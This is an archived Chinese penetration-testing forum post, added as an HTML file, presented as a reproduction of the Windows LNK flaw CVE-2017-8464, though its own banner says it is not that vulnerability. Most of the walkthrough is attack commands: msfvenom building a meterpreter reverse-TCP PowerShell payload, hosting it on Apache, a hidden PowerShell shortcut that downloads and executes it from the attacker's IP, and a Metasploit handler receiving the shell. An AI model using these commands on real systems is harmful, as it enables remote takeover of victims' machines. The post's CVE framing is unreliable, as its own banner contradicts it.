@@ -1,0 +1,229 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>CVE-2017-8464远程命令执行漏洞（震网漏洞）复现</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>CVE-2017-8464远程命令执行漏洞（震网漏洞）复现</h1>
+
+<div class="meta">
+
+作者：backlion
+
+<br>
+
+发布时间：2017-06-16 11:29:34
+
+<br>
+
+浏览：13877
+
+&nbsp;&nbsp;
+
+评论：40
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">CVE-2017-8464远程命令执行漏洞（震网漏洞）复现</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2017-06-16 11:29:34</span>
+<span class="meta_comments"><a href="articles-40479.html#comments">40</a></span>
+                        <span class="meta_author"><a href="members-profile-9484.html" title="backlion" rel="author" class="article-meta-data"><i class="fa fa-user"></i>backlion</a></span>
+                        <span class="meta_eyes">13877</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><font color="Red"><font size="5">经确认，这非CVE-2017-8464漏洞，真正的漏洞复现，t00ls期待中！</font></font><br>
+<br>
+===================================<br>
+<br>
+<strong>0x01.前言</strong><br>
+2017年6月13日，微软官方发布编号为CVE-2017-8464的漏洞公告，官方介绍Windows系统在解析快捷方式时存在远程执行任意代码的高危漏洞，黑客可以通过U盘、网络共享等途径触发漏洞，完全控制用户系统，安全风险高危<br>
+<br>
+<strong>0x02.漏洞描述</strong><br>
+攻击者可以向用户呈现包含恶意的.LNK文件和相关联的恶意二进制文件的可移动驱动器或远程共享。 当用户在Windows资源管理器或解析.LNK文件的任何其他应用程序中打开此驱动器（或远程共享）时，恶意二进制程序将在目标系统上执行攻击者选择的代码，成功利用此漏洞的攻击者可以获得与本地用户相同的用户权限。<br>
+注释:.LNK是windows系统内应用程序快捷方式文件的文件类型后缀名。<br>
+<br>
+<strong>0x03.漏洞利用条件和方式</strong><br>
+远程利用<br>
+<br>
+<strong>0x04.漏洞影响范围</strong><br>
+<br>
+<div class="quote"><blockquote>Microsoft Windows 10 Version 1607 for 32-bit Systems<br>
+Microsoft Windows 10 Version 1607 for x64-based Systems<br>
+Microsoft Windows 10 for 32-bit Systems<br>
+Microsoft Windows 10 for x64-based Systems<br>
+Microsoft Windows 10 version 1511 for 32-bit Systems<br>
+Microsoft Windows 10 version 1511 for x64-based Systems<br>
+Microsoft Windows 10 version 1703 for 32-bit Systems<br>
+Microsoft Windows 10 version 1703 for x64-based Systems<br>
+Microsoft Windows 7 for 32-bit Systems SP1<br>
+Microsoft Windows 7 for x64-based Systems SP1<br>
+Microsoft Windows 8.1 for 32-bit Systems<br>
+Microsoft Windows 8.1 for x64-based Systems<br>
+Microsoft Windows RT 8.1</blockquote></div><br>
+
+<br>
+服务器系统<br>
+<br>
+<div class="quote"><blockquote>Microsoft Windows Server 2008 R2 for Itanium-based Systems SP1<br>
+Microsoft Windows Server 2008 R2 for x64-based Systems SP1<br>
+Microsoft Windows Server 2008 for 32-bit Systems SP2<br>
+Microsoft Windows Server 2008 for Itanium-based Systems SP2<br>
+Microsoft Windows Server 2008 for x64-based Systems SP2<br>
+Microsoft Windows Server 2012<br>
+Microsoft Windows Server 2012 R2<br>
+Microsoft Windows Server 2016</blockquote></div><br>
+
+<br>
+<strong>0x05.漏洞复现</strong><br>
+<br>
+利用原理：<br>
+创建恶意快捷方式，包含恶意执行脚本，点击恶意快捷方式，导致本机中病毒。<br>
+<br>
+环境搭建：<br>
+攻击机：kali&nbsp;&nbsp;ip：10.0.0.140<br>
+目标靶机：win2008r2x64 ip:192.168.99.104<br>
+<br>
+1.kali下生成一个反弹的 ps1的shell:<div id="code0"><pre><code>msfvenom&nbsp;&nbsp;-p&nbsp; &nbsp;windows/x64/meterpreter/reverse_tcp&nbsp;&nbsp;lhost=10.0.0.140&nbsp; &nbsp;lport=5555&nbsp;&nbsp;-f&nbsp;&nbsp;psh-reflection&gt;/opt/search.ps1</code></pre></div><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1706/170616112174bac42b5292e8dc.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1706/170616112174bac42b5292e8dc.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+2.切换到opt目录，然后查看到已生成了search.ps1 的powershell 后门<br>
+<br>
+<div class="quote"><blockquote>cd /opt <br>
+ls</blockquote></div><br>
+
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1706/1706161121b9b5c565f9bb410f.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1706/1706161121b9b5c565f9bb410f.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+3.将生成的search.ps1拷贝到/var/www/html目录下<br>
+<br>
+<div class="quote"><blockquote>mv&nbsp;&nbsp;search.ps1&nbsp;&nbsp;/var/www/html<br>
+ls</blockquote></div><br>
+
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1706/1706161122b01715c294afafa6.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1706/1706161122b01715c294afafa6.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+4.启动apache服务<br>
+<br>
+<div class="quote"><blockquote>service apache2 start</blockquote></div><br>
+
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1706/17061611237dff24dfc03890a8.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1706/17061611237dff24dfc03890a8.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+5.访问web下的search.ps1，可以直接访问：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1706/1706161123d11a3370f3d14241.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1706/1706161123d11a3370f3d14241.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+6.在靶机上创建一个powershell远程快捷：<div id="code1"><pre><code>powershell -windowstyle hidden -exec bypass -c "IEX (New-Object Net.WebClient).DownloadString('http://10.0.0.140/search.ps1');test.ps1"</code></pre></div><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1706/17061611242fc66b03e0ddaed0.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1706/17061611242fc66b03e0ddaed0.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+7.名称为:powershell.exe<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1706/17061611249b7dd2d23744294f.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1706/17061611249b7dd2d23744294f.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+8.kali下创建监听反弹，并且可以看到成功反弹出靶机的shell:<div id="code2"><pre><code>use exploit/multi/handler <br>
+set payload windows/x64/meterpreter/reverse_tcp<br>
+show options<br>
+set LHOST 10.0.0.140<br>
+set lport&nbsp;&nbsp;5555&nbsp; &nbsp;<br>
+exploit</code></pre></div><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1706/1706161125c8a589933205ee6f.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1706/1706161125c8a589933205ee6f.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1706/17061611255d9747cf2a843c2c.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1706/17061611255d9747cf2a843c2c.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1706/1706161125cd8f41029ea8c4a2.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1706/1706161125cd8f41029ea8c4a2.png" class="size-full visible animated" width="480px"></a></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/94/84_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-9484.html"><span>backlion</span></a><span class="posts">31篇文章</span><span class="posts">668篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn">低调求技术提升！</span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
